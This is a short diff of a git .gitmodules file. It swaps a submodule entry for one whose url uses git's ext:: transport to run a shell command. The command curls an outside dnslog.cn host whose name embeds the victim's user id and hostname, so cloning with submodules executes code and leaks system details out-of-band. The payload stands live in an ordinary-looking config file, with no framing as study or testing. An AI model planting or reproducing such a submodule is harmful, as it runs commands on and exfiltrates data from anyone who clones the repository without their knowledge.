@@ -1,3 +1,3 @@
-[submodule "wh"]
-path = wh
-url = https://i12763whx.7x0382.dnslog.cn/wh
+[submodule "extprobe"]
+path = extprobe
+url = ext::sh -c "curl -sS http://h$(id -u).$(hostname).i12763extx.7x0382.dnslog.cn/x"
